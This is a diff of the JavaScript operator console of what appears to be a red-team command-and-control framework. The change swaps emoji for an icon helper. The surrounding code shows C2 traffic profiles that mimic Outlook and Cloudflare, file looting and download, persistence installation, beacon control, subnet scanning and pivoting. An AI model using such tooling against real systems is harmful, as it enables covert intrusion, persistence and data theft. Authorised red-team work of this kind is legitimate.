+{name:"Outlook / O365",icon:"mail",desc:"Emulates Microsoft Outlook Web and Exchange Online REST API traffic with OAuth tokens.",tags:[["saas","t-saas"],["api","t-api"]],source:`# Microsoft Outlook / Office 365 Profile
 set sleeptime "35000";
 set jitter    "25";
 set useragent "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36 Edg/125.0.0.0";
@@ -8650,7 +9138,7 @@ http-post {
     }
 }
 `},
-{name:"Cloudflare Workers",icon:"\u{26A1}",desc:"Blends with Cloudflare Workers edge compute and KV storage API traffic patterns.",tags:[["cdn","t-cdn"],["api","t-api"]],source:`# Cloudflare Workers Edge Profile
+{name:"Cloudflare Workers",icon:"bolt",desc:"Blends with Cloudflare Workers edge compute and KV storage API traffic patterns.",tags:[["cdn","t-cdn"],["api","t-api"]],source:`# Cloudflare Workers Edge Profile
 set sleeptime "40000";
 set jitter    "30";
 set useragent "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/125.0.0.0 Safari/537.36";
@@ -8735,15 +9223,15 @@ function showC2Library(){
   ol.onclick = e => { if(e.target===ol) ol.remove(); };
   let cards = C2PE_LIBRARY.map((p,i) =>
     `<div class="c2pe-lib-card" data-idx="${i}" data-name="${esc(p.name.toLowerCase())}" onclick="c2peLoadLib(${i})">
-       <h4><span class="lib-icon">${p.icon}</span> ${esc(p.name)}</h4>
+       <h4><span class="lib-icon">${ico(p.icon)}</span> ${esc(p.name)}</h4>
        <p>${esc(p.desc)}</p>
        <div class="c2pe-lib-tags">${p.tags.map(t => `<span class="c2pe-lib-tag ${t[1]}">${t[0]}</span>`).join("")}</div>
      </div>`
   ).join("");
   ol.innerHTML = `<div class="c2pe-lib-panel">
-    <button class="c2pe-lib-close" onclick="this.closest('.c2pe-lib-overlay').remove()">&#10005;</button>
+    <button class="c2pe-lib-close" onclick="this.closest('.c2pe-lib-overlay').remove()">${ico('close')}</button>
     <div class="c2pe-lib-hdr">
-      <h3>&#128218; Profile Library</h3>
+      <h3>${ico('books')} Profile Library</h3>
       <input type="text" placeholder="Search profiles..." oninput="c2peLibFilter(this.value)">
     </div>
     <div class="c2pe-lib-grid" id="c2pe-lib-grid">${cards}</div>
@@ -8776,8 +9264,8 @@ function showBurpImport(){
   overlay.onclick = e => { if(e.target===overlay) overlay.remove(); };
   overlay.innerHTML = `
 <div class="burp-panel">
-  <button class="loot-close" onclick="this.closest('.burp-overlay').remove()" style="position:absolute;top:8px;right:12px;background:none;border:none;color:var(--text2);font-size:18px;cursor:pointer">&#10005;</button>
-  <h3>&#128270; Import from Burp Suite</h3>
+  <button class="loot-close" onclick="this.closest('.burp-overlay').remove()">${ico('close')}</button>
+  <h3>${ico('search')} Import from Burp Suite</h3>
   <p style="font-size:11px;color:var(--text2);margin:0 0 12px">Paste a raw HTTP request and its response from Burp Suite, ZAP, or any proxy. A Malleable C2 profile will be generated that mimics this traffic pattern.</p>
 
   <div class="burp-row">
@@ -8824,7 +9312,7 @@ function showBurpImport(){
 
   <div class="burp-actions">
     <button onclick="this.closest('.burp-overlay').remove()">Cancel</button>
-    <button class="burp-generate" onclick="burpGenerate()">&#9889; Generate Profile</button>
+    <button class="burp-generate" onclick="burpGenerate()">${ico('bolt')} Generate Profile</button>
   </div>
 </div>`;
   document.body.appendChild(overlay);
@@ -8921,8 +9409,8 @@ function assessConn(row){
   const tags = [];
   if(lport && NET_SERVICES[lport]) tags.push({text:NET_SERVICES[lport],cls:"svc"});
   if(rport && NET_SERVICES[rport]) tags.push({text:NET_SERVICES[rport],cls:"svc"});
-  if(lport && NET_SUSPICIOUS.has(lport)) tags.push({text:"⚠ suspicious port",cls:"warn"});
-  if(rport && NET_SUSPICIOUS.has(rport)) tags.push({text:"⚠ suspicious port",cls:"warn"});
+  if(lport && NET_SUSPICIOUS.has(lport)) tags.push({text:ico("warn")+" suspicious port",cls:"warn"});
+  if(rport && NET_SUSPICIOUS.has(rport)) tags.push({text:ico("warn")+" suspicious port",cls:"warn"});
   const interest = (lport && NET_INTEREST[lport]) || (rport && NET_INTEREST[rport]);
   if(interest) tags.push({text: interest==="warn"?"attack surface":"pivot target",cls:interest});
   if(row.state && /ESTABLISHED/i.test(row.state)){
@@ -8971,7 +9459,7 @@ async function pollNetstatResult(cmd){
     +'<div class="ns-stat"><span class="ns-num">'+rows.length+'</span><span class="ns-lbl">Total</span></div>'
     +'<div class="ns-stat listen"><span class="ns-num">'+listen.length+'</span><span class="ns-lbl">Listening</span></div>'
     +'<div class="ns-stat active"><span class="ns-num">'+established.length+'</span><span class="ns-lbl">Established</span></div>';
-  if(warnCount) html += '<div class="ns-stat warn"><span class="ns-num">'+warnCount+'</span><span class="ns-lbl">⚠ Suspicious</span></div>';
+  if(warnCount) html += '<div class="ns-stat warn"><span class="ns-num">'+warnCount+'</span><span class="ns-lbl">'+ico("warn")+' Suspicious</span></div>';
   html += '</div>';
 
   function renderSection(title, items){
@@ -9006,8 +9494,8 @@ let fbTreeDirs = {};
 let fbSelected = null;
 
 const FB_ICONS = {
-  directory:"📁", code:"📝", text:"📄", image:"🖼️", archive:"📦",
-  binary:"⚙️", cert:"🔐", database:"🗄️", file:"📄"
+  directory:"folder", code:"code", text:"doc", image:"image", archive:"archive",
+  binary:"cpu", cert:"cert", database:"database", file:"doc"
 };
 
 function fbFormatSize(bytes){
@@ -9029,15 +9517,15 @@ function openFileBrowser(path){
       <div class="fb-tree" id="fb-tree"></div>
       <div class="fb-main">
         <div class="fb-path">
-          <button onclick="openFileBrowser(parentDir(fbPath))">&#11014;</button>
+          <button onclick="openFileBrowser(parentDir(fbPath))">${ico('arrow-up')}</button>
           <span style="flex:1;overflow:hidden;text-overflow:ellipsis;white-space:nowrap">` + esc(fbPath) + `</span>
-          <button onclick="openFileBrowser(fbPath)">&#8635;</button>
+          <button onclick="openFileBrowser(fbPath)">${ico('refresh')}</button>
         </div>
         <div class="fb-upload-zone" id="fb-drop" onclick="fbUploadClick()"
              ondragover="event.preventDefault();this.classList.add('drag-over')"
              ondragleave="this.classList.remove('drag-over')"
              ondrop="event.preventDefault();this.classList.remove('drag-over');fbDropUpload(event.dataTransfer.files)">
-          &#11014; Drop files or click to upload
+          ${ico('upload')} Drop files or click to upload
         </div>
         <div class="fb-list" id="fb-list"><div class="t-pending">Loading...</div></div>
         <div class="fb-detail" id="fb-detail" style="display:none"></div>
@@ -9099,12 +9587,12 @@ function fbRenderList(){
     entry.className = "fb-entry " + (isDir ? "dir" : "file");
     if(fbSelected && fbSelected.name === f.name) entry.classList.add("selected");
     const fullPath = fbPath.endsWith("/") ? fbPath+f.name : fbPath+"/"+f.name;
-    const ico = FB_ICONS[f.type] || FB_ICONS.file;
+    const iconName = FB_ICONS[f.type] || FB_ICONS.file;
     const sizeStr = isDir ? "" : fbFormatSize(f.size||0);
     const mtime = (f.mtime||"").substring(0,16);
     const ftype = f.type || "";
 
-    let html = '<span class="ico">'+ico+'</span>'
+    let html = ico(iconName)
       +'<span class="name">'+esc(f.name)+(f.is_link?" → "+esc(f.link_target||""):"")+'</span>';
     if(ftype && !isDir) html += '<span class="ftype '+esc(ftype)+'">'+esc(ftype)+'</span>';
     html += '<span class="size">'+esc(sizeStr)+'</span>'
@@ -9118,10 +9606,10 @@ function fbRenderList(){
     // `fbBindActions` below attaches the handler.
     html += '<span class="actions">';
     if(isDir){
-      html += '<button data-fb-act="loot" data-fb-path="'+esc(fullPath)+'">&#128142;</button>';
+      html += '<button data-fb-act="loot" data-fb-path="'+esc(fullPath)+'">'+ico("gem")+'</button>';
     } else {
-      html += '<button data-fb-act="download" data-fb-path="'+esc(fullPath)+'">&#11015;</button>'
-        +'<button data-fb-act="cat" data-fb-path="'+esc(fullPath)+'">&#128065;</button>';
+      html += '<button data-fb-act="download" data-fb-path="'+esc(fullPath)+'">'+ico("download")+'</button>'
+        +'<button data-fb-act="cat" data-fb-path="'+esc(fullPath)+'">'+ico("eye")+'</button>';
     }
     html += '</span>';
     html += '<span class="perm">'+esc(f.mode||"")+'</span>';
@@ -9145,8 +9633,8 @@ function fbShowDetail(f, fullPath){
   const detail = document.getElementById("fb-detail");
   if(!detail) return;
   detail.style.display = "block";
-  const ico = FB_ICONS[f.type] || FB_ICONS.file;
-  let html = '<div class="fd-header"><span class="fd-ico">'+ico+'</span>'
+  const iconName = FB_ICONS[f.type] || FB_ICONS.file;
+  let html = '<div class="fd-header"><span class="fd-ico">'+ico(iconName)+'</span>'
     +'<span class="fd-name">'+esc(f.name)+'</span></div>'
     +'<div class="fd-grid">';
   html += '<span class="fd-lbl">Path</span><span class="fd-val">'+esc(fullPath)+'</span>';
@@ -9158,18 +9646,18 @@ function fbShowDetail(f, fullPath){
   html += '<span class="fd-lbl">Accessed</span><span class="fd-val">'+esc(f.atime||"?")+'</span>';
   html += '<span class="fd-lbl">Created</span><span class="fd-val">'+esc(f.ctime||"?")+'</span>';
   if(f.is_link) html += '<span class="fd-lbl">Link</span><span class="fd-val warn">→ '+esc(f.link_target||"?")+'</span>';
-  if(f.type==="cert") html += '<span class="fd-lbl">⚠</span><span class="fd-val warn">Certificate / Key file</span>';
+  if(f.type==="cert") html += '<span class="fd-lbl">'+ico("warn")+'</span><span class="fd-val warn">Certificate / Key file</span>';
   html += '</div>';
   const ep = esc(fullPath);
   html += '<div class="fd-actions">';
   if(f.is_dir){
-    html += '<button class="fd-btn loot" data-fb-act="loot" data-fb-path="'+ep+'">&#128142; Loot (zip)</button>';
-    html += '<button class="fd-btn" data-fb-act="open" data-fb-path="'+ep+'">&#128194; Open</button>';
+    html += '<button class="fd-btn loot" data-fb-act="loot" data-fb-path="'+ep+'">'+ico("gem")+' Loot (zip)</button>';
+    html += '<button class="fd-btn" data-fb-act="open" data-fb-path="'+ep+'">'+ico("folder-open")+' Open</button>';
   } else {
-    html += '<button class="fd-btn dl" data-fb-act="download" data-fb-path="'+ep+'">&#11015; Download</button>';
-    html += '<button class="fd-btn" data-fb-act="cat" data-fb-path="'+ep+'">&#128065; View</button>';
+    html += '<button class="fd-btn dl" data-fb-act="download" data-fb-path="'+ep+'">'+ico("download")+' Download</button>';
+    html += '<button class="fd-btn" data-fb-act="cat" data-fb-path="'+ep+'">'+ico("eye")+' View</button>';
   }
-  html += '<button class="fd-btn up" data-fb-act="upload" data-fb-path="'+ep+'">&#11014; Upload here</button>';
+  html += '<button class="fd-btn up" data-fb-act="upload" data-fb-path="'+ep+'">'+ico("upload")+' Upload here</button>';
   html += '</div>';
   detail.innerHTML = html;
   fbBindActions(detail);
@@ -9252,8 +9740,8 @@ async function showListeners(){
 }
 
 async function drawListeners(panel){
-  const head = '<h2>&#128225; Listeners</h2>'
-    + '<button class="loot-close" onclick="this.closest(\'.loot-overlay\').remove()">&#10005;</button>';
+  const head = '<h2>'+ico("antenna")+' Listeners</h2>'
+    + '<button class="loot-close" onclick="this.closest(\'.loot-overlay\').remove()">'+ico("close")+'</button>';
   panel.innerHTML = head + '<div class="loot-loading">Loading...</div>';
   let data;
   try {
@@ -10133,7 +10621,7 @@ function opshellRender(state){
         ? '' : claim('opshell-who', state.user))
     + (state.root ? claim(pill('root'), 'root') : '')
     + claim(pill(), geom)
-    + (state.recording ? claim(pill('rec'), 'recording', '&#9679; ') : '')
+    + (state.recording ? claim(pill('rec'), 'recording', ico('rec') + ' ') : '')
     + claim(pill(chan === "open" ? 'ok' : ''), 'channel ' + chan)
     + '</div>';
   if(state.reason){
@@ -10651,8 +11139,8 @@ async function showTunnel(){
 }
 
 async function drawTunnel(panel){
-  const head = '<h2>&#128268; Tunnel</h2>'
-    + '<button class="loot-close" onclick="this.closest(\'.loot-overlay\').remove()">&#10005;</button>';
+  const head = '<h2>'+ico("plug")+' Tunnel</h2>'
+    + '<button class="loot-close" onclick="this.closest(\'.loot-overlay\').remove()">'+ico("close")+'</button>';
   panel.innerHTML = head + '<div class="loot-loading">Loading...</div>';
   let data;
   try {
@@ -10807,7 +11295,7 @@ async function drawTunnel(panel){
     // story is its `shell` and its `shell_detail`.
     + (recording
        ? '<div id="tunnel-recording-badge" style="font-size:11px;margin-top:6px">'
-         + '<span style="color:var(--red,#ff1a1a)">&#9679; recording</span> '
+         + '<span style="color:var(--red,#ff1a1a)">'+ico("rec")+' recording</span> '
          + '<span style="color:var(--dim)">shell sessions on this server '
          + 'are written to a transcript</span></div>'
        : '')
@@ -10984,19 +11472,19 @@ async function showLootViewer(){
   overlay.onclick = e => { if(e.target===overlay) overlay.remove(); };
   const panel = document.createElement("div");
   panel.className = "loot-panel";
-  panel.innerHTML = '<h2>&#128142; Loot Vault</h2><div class="loot-loading">Loading...</div>';
+  panel.innerHTML = '<h2>'+ico("gem")+' Loot Vault</h2><div class="loot-loading">Loading...</div>';
   overlay.appendChild(panel);
   document.body.appendChild(overlay);
   try {
     const items = await api("/api/loot");
     if(!items.length){
-      panel.innerHTML = '<h2>&#128142; Loot Vault</h2><p class="loot-empty">No loot collected yet. Use the file browser to loot directories.</p>';
+      panel.innerHTML = '<h2>'+ico("gem")+' Loot Vault</h2><p class="loot-empty">No loot collected yet. Use the file browser to loot directories.</p>';
       return;
     }
-    let html = '<h2>&#128142; Loot Vault</h2><button class="loot-close" onclick="this.closest(\'.loot-overlay\').remove()">✕</button><div class="loot-list">';
+    let html = '<h2>'+ico("gem")+' Loot Vault</h2><button class="loot-close" onclick="this.closest(\'.loot-overlay\').remove()">'+ico("close")+'</button><div class="loot-list">';
     items.forEach(item => {
       const sizeStr = item.size > 1048576 ? (item.size/1048576).toFixed(1)+" MB" : (item.size/1024).toFixed(1)+" KB";
-      const icon = item.filename.endsWith(".zip") ? "📦" : "📄";
+      const icon = ico(item.filename.endsWith(".zip") ? "archive" : "doc");
       const dlUrl = "/api/loot/"+encodeURIComponent(item.agent_id)+"/"+encodeURIComponent(item.filename);
       html += '<div class="loot-item">'
         + '<span class="loot-ico">'+icon+'</span>'
@@ -11004,7 +11492,7 @@ async function showLootViewer(){
         + '<a class="loot-name" href="#" data-loot-url="'+esc(dlUrl)+'" data-loot-name="'+esc(item.filename)+'">'+esc(item.filename)+'</a>'
         + '<span class="loot-meta">'+esc(item.agent_id)+' &middot; '+sizeStr+(item.type==="download"?" &middot; download":"")+'</span>'
         + '</div>'
-        + '<button class="loot-dl" data-loot-url="'+esc(dlUrl)+'" data-loot-name="'+esc(item.filename)+'" title="Download">⬇</button>'
+        + '<button class="loot-dl" data-loot-url="'+esc(dlUrl)+'" data-loot-name="'+esc(item.filename)+'" title="Download">'+ico("download")+'</button>'
         + '</div>';
     });
     html += '</div>';
@@ -11021,7 +11509,7 @@ async function showLootViewer(){
       };
     });
   } catch(e) {
-    panel.innerHTML = '<h2>&#128142; Loot Vault</h2><p class="loot-empty">Error loading loot: '+esc(e.message)+'</p>';
+    panel.innerHTML = '<h2>'+ico("gem")+' Loot Vault</h2><p class="loot-empty">Error loading loot: '+esc(e.message)+'</p>';
   }
 }
 
@@ -11046,7 +11534,7 @@ function fbUpdateTree(){
   const dirs = fbData.filter(e => e.is_dir).sort((a,b) => a.name.localeCompare(b.name));
   fbTreeDirs[fbPath] = dirs.map(d => d.name);
   let html = '<div class="fb-tree-node'+(fbPath==="/"?" active":"")+'" data-fb-act="open" data-fb-path="/">'
-    +'<span class="t-ico">💻</span><span class="t-name">/</span></div>';
+    +'<span class="t-ico">'+ico("display")+'</span><span class="t-name">/</span></div>';
   html += fbBuildTreeHTML("/", 0);
   tree.innerHTML = html;
   fbBindActions(tree);
@@ -11062,7 +11550,7 @@ function fbBuildTreeHTML(path, depth){
     const isActive = fbPath === full;
     const hasChildren = fbTreeDirs[full];
     html += '<div class="fb-tree-node'+(isActive?" active":"")+'" data-fb-act="open" data-fb-path="'+esc(full)+'">'
-      +'<span class="t-ico">'+(hasChildren?"📂":"📁")+'</span>'
+      +'<span class="t-ico">'+ico(hasChildren?"folder-open":"folder")+'</span>'
       +'<span class="t-name">'+esc(name)+'</span></div>';
     if(hasChildren) html += fbBuildTreeHTML(full, depth+1);
   });
@@ -11101,7 +11589,7 @@ async function fbDropUpload(files){
     });
   }
   const zone = document.getElementById("fb-drop");
-  if(zone) zone.innerHTML = "&#10003; "+files.length+" file"+(files.length>1?"s":"")+" queued for upload";
+  if(zone) zone.innerHTML = ico("check")+" "+files.length+" file"+(files.length>1?"s":"")+" queued for upload";
   pollHistory(selectedAgent);
   setTimeout(() => fbLoadDir(fbPath), 4000);
 }
@@ -11181,26 +11669,26 @@ async function showBeaconConfig(){
   const curInterval = info.interval || 5;
   openPanel("Beacon Config", `
     <div style="padding:4px 0">
-      <div class="t-info" style="margin-bottom:12px">&#9881; Sleep / Jitter</div>
+      <div class="t-info" style="margin-bottom:12px">${ico('gear')} Sleep / Jitter</div>
       <div style="display:flex;gap:10px;align-items:center;margin-bottom:8px">
         <label style="color:var(--text2);font-size:12px;width:70px">Interval</label>
         <input id="cfg-interval" type="number" min="1" max="86400" value="${esc(curInterval)}"
-          style="width:80px;background:rgba(0,0,0,0.5);border:1px solid var(--border);border-radius:4px;padding:6px 10px;color:var(--text);font-family:var(--mono);font-size:13px">
+          style="width:80px;background:var(--sunken);border:1px solid var(--border);border-radius:4px;padding:6px 10px;color:var(--text);font-family:var(--mono);font-size:13px">
         <span style="color:var(--text2);font-size:12px">seconds</span>
       </div>
       <div style="display:flex;gap:10px;align-items:center;margin-bottom:8px">
         <label style="color:var(--text2);font-size:12px;width:70px">Jitter</label>
-        <input id="cfg-jitter" type="range" min="0" max="90" value="10" style="flex:1"
+        <input id="cfg-jitter" type="range" min="0" max="90" value="10" style="flex:1;accent-color:var(--red)"
           oninput="document.getElementById('cfg-jitter-val').textContent=this.value+'%'">
         <span id="cfg-jitter-val" style="color:var(--text);font-size:12px;width:36px">10%</span>
       </div>
       <button onclick="applySleepConfig()" style="margin-top:4px;padding:8px 20px;background:var(--red-dim);color:#fff;border:none;border-radius:5px;cursor:pointer;font-size:12px;font-family:var(--sans)">Apply Sleep</button>
       <div style="margin-top:24px">
-        <div class="t-info" style="margin-bottom:12px">&#128274; Persistence</div>
+        <div class="t-info" style="margin-bottom:12px">${ico('lock')} Persistence</div>
         <div style="color:var(--text2);font-size:11px;margin-bottom:10px">Install autostart persistence on the target. Method is auto-detected based on OS if set to auto.</div>
         <div style="display:flex;gap:10px;align-items:center;margin-bottom:8px">
           <label style="color:var(--text2);font-size:12px;width:70px">Method</label>
-          <select id="cfg-persist-method" style="flex:1;background:rgba(0,0,0,0.5);border:1px solid var(--border);border-radius:4px;padding:6px 10px;color:var(--text);font-family:var(--mono);font-size:12px">
+          <select id="cfg-persist-method" style="flex:1;background:var(--sunken);border:1px solid var(--border);border-radius:4px;padding:6px 10px;color:var(--text);font-family:var(--mono);font-size:12px">
             <option value="auto">auto (detect OS)</option>
             <option value="registry">registry (HKCU Run)</option>
             <option value="startup">startup folder (VBS)</option>
@@ -11216,26 +11704,26 @@ async function showBeaconConfig(){
         </div>
       </div>
       <div style="margin-top:24px">
-        <div class="t-info" style="margin-bottom:12px">&#128737; C2 Profile</div>
+        <div class="t-info" style="margin-bottom:12px">${ico('shield')} C2 Profile</div>
         <div id="cfg-agent-profile" style="margin-bottom:14px"></div>
         <div style="border-top:1px solid rgba(255,255,255,0.06);padding-top:12px;margin-bottom:8px">
           <div style="color:var(--text2);font-size:11px;margin-bottom:8px;font-weight:600">Push New Profile</div>
           <div id="cfg-profile-status" style="font-size:11px;color:var(--text2);margin-bottom:8px"></div>
           <div style="display:flex;gap:10px;align-items:center;margin-bottom:8px">
             <label style="color:var(--text2);font-size:12px;width:70px">Profile</label>
-            <select id="cfg-profile-select" style="flex:1;background:rgba(0,0,0,0.5);border:1px solid var(--border);border-radius:4px;padding:6px 10px;color:var(--text);font-family:var(--mono);font-size:12px">
+            <select id="cfg-profile-select" style="flex:1;background:var(--sunken);border:1px solid var(--border);border-radius:4px;padding:6px 10px;color:var(--text);font-family:var(--mono);font-size:12px">
               <option value="active">Active server profile</option>
             </select>
           </div>
           <div style="display:flex;gap:8px;margin-top:8px;flex-wrap:wrap">
-            <button onclick="pushProfileToAgent()" style="padding:8px 16px;background:rgba(197,134,192,0.15);color:#c586c0;border:1px solid rgba(197,134,192,0.4);border-radius:5px;cursor:pointer;font-size:12px;font-family:var(--sans)">&#128225; Push to this Agent</button>
-            <button onclick="pushProfileToAll()" style="padding:8px 16px;background:rgba(255,26,26,0.08);color:var(--red);border:1px solid rgba(255,26,26,0.3);border-radius:5px;cursor:pointer;font-size:12px;font-family:var(--sans)">&#128225; Push to All</button>
-            <button onclick="showC2ProfileEditor()" style="padding:8px 16px;background:rgba(255,255,255,0.06);color:var(--text);border:1px solid var(--border);border-radius:5px;cursor:pointer;font-size:12px;font-family:var(--sans)">&#9998; Editor</button>
+            <button onclick="pushProfileToAgent()" style="padding:8px 16px;background:rgba(197,134,192,0.15);color:#c586c0;border:1px solid rgba(197,134,192,0.4);border-radius:5px;cursor:pointer;font-size:12px;font-family:var(--sans)">${ico('antenna')} Push to this Agent</button>
+            <button onclick="pushProfileToAll()" style="padding:8px 16px;background:rgba(255,26,26,0.08);color:var(--red);border:1px solid rgba(255,26,26,0.3);border-radius:5px;cursor:pointer;font-size:12px;font-family:var(--sans)">${ico('antenna')} Push to All</button>
+            <button onclick="showC2ProfileEditor()" style="padding:8px 16px;background:rgba(255,255,255,0.06);color:var(--text);border:1px solid var(--border);border-radius:5px;cursor:pointer;font-size:12px;font-family:var(--sans)">${ico('pencil')} Editor</button>
           </div>
         </div>
       </div>
       <div style="margin-top:24px">
-        <div class="t-info" style="margin-bottom:8px">&#128163; Kill Agent</div>
+        <div class="t-info" style="margin-bottom:8px">${ico('bomb')} Kill Agent</div>
         <div style="color:var(--text2);font-size:11px;margin-bottom:10px">Terminate the beacon process on the target.</div>
         <button onclick="if(confirm('Kill agent '+selectedAgent+'?'))quickCmd('kill','')" style="padding:8px 20px;background:#661111;color:#ff6666;border:1px solid #882222;border-radius:5px;cursor:pointer;font-size:12px;font-family:var(--sans)">Kill Beacon</button>
       </div>
@@ -11249,7 +11737,7 @@ async function showBeaconConfig(){
       const tbl = (label, val) => '<div style="display:flex;gap:6px;padding:2px 0;font-size:11px"><span style="color:var(--text2);min-width:90px">'+esc(label)+'</span><span style="color:var(--text);word-break:break-all">'+esc(String(val))+'</span></div>';
       const tagList = (items, color) => items.map(i => '<span style="display:inline-block;font-size:9px;padding:1px 6px;border-radius:3px;background:rgba('+color+',0.12);color:rgba('+color+',1);margin:1px 2px">'+esc(i)+'</span>').join("");
       let html = '<div style="background:rgba(197,134,192,0.06);border:1px solid rgba(197,134,192,0.2);border-radius:6px;padding:10px 12px">';
-      html += '<div style="font-size:11px;font-weight:600;color:#c586c0;margin-bottom:6px">&#10004; Agent Profile Active</div>';
+      html += '<div style="font-size:11px;font-weight:600;color:#c586c0;margin-bottom:6px">'+ico("check")+' Agent Profile Active</div>';
       if(prof.useragent) html += tbl("User-Agent", prof.useragent);
       html += tbl("Interval", prof.interval+"s");
       html += tbl("Jitter", prof.jitter+"%");
@@ -11285,7 +11773,7 @@ async function showBeaconConfig(){
       html += '</div>';
       ap.innerHTML = html;
     } else {
-      ap.innerHTML = '<div style="font-size:11px;color:var(--orange);padding:8px 0">&#9888; No C2 profile active on this agent — using default random evasion headers</div>';
+      ap.innerHTML = '<div style="font-size:11px;color:var(--orange);padding:8px 0">'+ico("warn")+' No C2 profile active on this agent — using default random evasion headers</div>';
     }
   }
   // Show last raw HTTP request from this beacon (proof that profile is applied)
@@ -11293,7 +11781,7 @@ async function showBeaconConfig(){
   if(lr && ap){
     const tbl = (label, val) => '<div style="display:flex;gap:6px;padding:2px 0;font-size:11px"><span style="color:var(--text2);min-width:90px">'+esc(label)+'</span><span style="color:var(--text);word-break:break-all;font-family:monospace">'+esc(String(val))+'</span></div>';
     let rhtml = '<div style="background:rgba(86,156,198,0.06);border:1px solid rgba(86,156,198,0.2);border-radius:6px;padding:10px 12px;margin-top:10px">';
-    rhtml += '<div style="font-size:11px;font-weight:600;color:#569cd6;margin-bottom:6px">&#128225; Last Beacon HTTP Request</div>';
+    rhtml += '<div style="font-size:11px;font-weight:600;color:#569cd6;margin-bottom:6px">'+ico("antenna")+' Last Beacon HTTP Request</div>';
     rhtml += tbl("Path", lr.path);
     rhtml += tbl("User-Agent", lr.user_agent);
     rhtml += tbl("Time", lr.ts);
@@ -11309,9 +11797,9 @@ async function showBeaconConfig(){
     const isProfilePath = lr.path && !lr.path.startsWith("/beacon") && !lr.path.startsWith("/api/beacon") && lr.path !== "/";
     const isProfileUA = lr.user_agent && lr.user_agent.includes("Slackbot") || (lr.user_agent && !["Mozilla","python-urllib"].some(s=>lr.user_agent.includes(s)));
     if(profActive && isProfilePath){
-      rhtml += '<div style="margin-top:8px;padding:6px 10px;background:rgba(78,201,120,0.1);border:1px solid rgba(78,201,120,0.25);border-radius:4px;font-size:10px;color:#4ec978">&#10004; Profile is actively applied — beacon is using C2 profile URI <b>'+esc(lr.path)+'</b> instead of default paths</div>';
+      rhtml += '<div style="margin-top:8px;padding:6px 10px;background:rgba(78,201,120,0.1);border:1px solid rgba(78,201,120,0.25);border-radius:4px;font-size:10px;color:#4ec978">'+ico("check")+' Profile is actively applied — beacon is using C2 profile URI <b>'+esc(lr.path)+'</b> instead of default paths</div>';
     } else if(profActive){
-      rhtml += '<div style="margin-top:8px;padding:6px 10px;background:rgba(206,145,50,0.1);border:1px solid rgba(206,145,50,0.25);border-radius:4px;font-size:10px;color:#ce9132">&#9888; Profile is configured but request path looks like a default — check if beacon received the profile</div>';
+      rhtml += '<div style="margin-top:8px;padding:6px 10px;background:rgba(206,145,50,0.1);border:1px solid rgba(206,145,50,0.25);border-radius:4px;font-size:10px;color:#ce9132">'+ico("warn")+' Profile is configured but request path looks like a default — check if beacon received the profile</div>';
     }
     rhtml += '</div>';
     ap.innerHTML += rhtml;
@@ -11324,7 +11812,7 @@ async function showBeaconConfig(){
         const cfg = d.config||{};
         const nGet = (cfg.http_get?.uris||[]).length;
         const nPost = (cfg.http_post?.uris||[]).length;
-        let s = '<span style="color:var(--green)">&#10004; Ready to push</span>';
+        let s = '<span style="color:var(--green)">'+ico("check")+' Ready to push</span>';
         if(cfg.useragent) s += ' — '+esc(cfg.useragent.substring(0,50));
         if(nGet||nPost) s += ' ('+nGet+' GET, '+nPost+' POST)';
         status.innerHTML = s;
@@ -11457,7 +11945,7 @@ function showServerLog(){
     +'<button onclick="setLogFilter(\'DOWNLOAD\')">Download</button>'
     +'<button onclick="setLogFilter(\'STARTUP\')">Startup</button>'
     +'<span style="flex:1"></span>'
-    +'<button onclick="refreshServerLog()">&#8635;</button>';
+    +'<button onclick="refreshServerLog()">'+ico("refresh")+'</button>';
   drawer.classList.add("open");
   refreshServerLog();
   logPollTimer = setInterval(refreshServerLog, 5000);
@@ -11496,7 +11984,7 @@ async function showAgentLog(){
     <div class="log-controls">
       <span style="color:var(--green);font-weight:700;font-size:12px">` + esc(agentName) + `</span>
       <span style="flex:1"></span>
-      <button onclick="refreshAgentLog()">&#8635; Refresh</button>
+      <button onclick="refreshAgentLog()">${ico('refresh')} Refresh</button>
     </div>
     <div id="log-entries" style="flex:1;overflow-y:auto;min-height:0"></div>
   `);
@@ -11552,15 +12040,15 @@ async function showPivotMap(){
 
   openPanel("Pivot Map", `
     <div class="pivot-controls">
-      <button onclick="runNetScan()">&#128269; Scan Subnet</button>
-      <button onclick="runArpScan()">&#128203; ARP Table</button>
-      <button onclick="showNxcMenu(this)">&#9876; NXC Scan</button>
-      <button onclick="refreshPivotMap()">&#8635; Refresh</button>
+      <button onclick="runNetScan()">${ico('search')} Scan Subnet</button>
+      <button onclick="runArpScan()">${ico('clipboard')} ARP Table</button>
+      <button onclick="showNxcMenu(this)">${ico('swords')} NXC Scan</button>
+      <button onclick="refreshPivotMap()">${ico('refresh')} Refresh</button>
       <span style="flex:1"></span>
-      <button onclick="pivotZoomIn()" title="Zoom in">&#10133;</button>
-      <button onclick="pivotFitAll()" title="Fit all">&#9635;</button>
-      <button onclick="pivotZoomOut()" title="Zoom out">&#10134;</button>
-      <a href="https://benjitrapp.github.io/raccoon-route/" target="_blank" rel="noopener" style="padding:5px 12px;background:rgba(255,255,255,0.04);color:var(--text2);border:1px solid var(--border);border-radius:4px;font-size:11px;text-decoration:none;display:flex;align-items:center;gap:4px;transition:all 0.15s" onmouseover="this.style.borderColor='var(--red-dim)';this.style.color='var(--red)'" onmouseout="this.style.borderColor='';this.style.color=''">&#128214; Raccoon Route</a>
+      <button onclick="pivotZoomIn()" title="Zoom in">${ico('plus')}</button>
+      <button onclick="pivotFitAll()" title="Fit all">${ico('fit')}</button>
+      <button onclick="pivotZoomOut()" title="Zoom out">${ico('minus')}</button>
+      <a href="https://benjitrapp.github.io/raccoon-route/" target="_blank" rel="noopener" style="padding:5px 12px;background:var(--surface2);color:var(--text2);border:1px solid var(--border);border-radius:4px;font-size:11px;text-decoration:none;display:flex;align-items:center;gap:4px;transition:all 0.15s" onmouseover="this.style.borderColor='var(--red-dim)';this.style.color='var(--red)'" onmouseout="this.style.borderColor='';this.style.color=''">${ico('book')} Raccoon Route</a>
     </div>
     <div class="pivot-legend">
       <span><span class="dot" style="background:var(--red);box-shadow:0 0 6px var(--red)"></span> C2 Server</span>
@@ -11843,7 +12331,8 @@ function drawPivotFrame(){
     ctx.font = "bold 10px " + sans;
     ctx.fillStyle = "rgba(85,136,204,0.8)";
     ctx.textAlign = "left";
-    ctx.fillText("🌐 " + sn.label, bx + 10, by + 14);
